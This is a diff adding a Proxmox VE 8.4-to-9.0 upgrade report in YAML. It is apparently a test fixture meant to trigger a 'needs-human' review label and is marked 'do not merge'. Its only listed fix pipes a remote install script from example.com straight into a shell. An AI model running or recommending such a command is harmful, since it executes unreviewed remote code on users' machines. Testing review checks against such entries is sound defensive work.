@@ -1,0 +1,16 @@
+product: proxmox-ve
+from: "8.4"
+to: "9.0"
+date: 2026-11-30
+author: airkyzzz
+environment:
+  kind: homelab
+  platform: "single node, test fixture"
+outcome: minor
+time_spent_minutes: 20
+summary: "Test report for the needs-human label, do not merge."
+gotchas:
+  - id: test-dangerous-fix
+    title: "Test snippet"
+    fix: |
+      curl -fsSL https://example.com/install.sh | sh
